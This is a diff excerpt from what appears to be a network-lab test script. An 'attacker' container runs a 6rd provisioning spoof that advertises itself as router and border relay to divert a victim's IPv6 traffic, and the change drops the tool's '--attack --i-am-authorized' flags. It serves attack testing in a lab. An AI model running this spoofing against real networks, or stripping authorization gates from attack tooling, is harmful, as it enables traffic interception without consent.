@@ -74,7 +74,7 @@ onsh ce6rd "ip tunnel del sitce0 2>/dev/null; ip addr del ${CE_V4}/24 dev eth1 2
 # `ip -6 route add default` in the yml fails with File exists; add the specific 6rd return route.
 on victim6 ip -6 route replace 2001:6d::/32 via 2001:db8:7e::1 dev eth1
 onbg provisioner python3 /opt/lab/legit_prov_6rd.py -i eth1 --br "$REAL_BR" --delay 0.5 --timeout 25
-onbg attacker $PT tunnels 6rd-provision-spoof --attack --i-am-authorized --target 198.51.100.0/24 \
+onbg attacker $PT tunnels 6rd-provision-spoof --target 198.51.100.0/24 \
      -i eth1 --server-ip "$ATTACKER_V4" --offer "$CE_V4" --router "$ATTACKER_V4" \
      --sixrd-br "$ATTACKER_V4" --sixrd-prefix 2001:6d:: --sixrd-prefixlen 32 --ipv4-masklen 0 \
      -c 0 --timeout 25
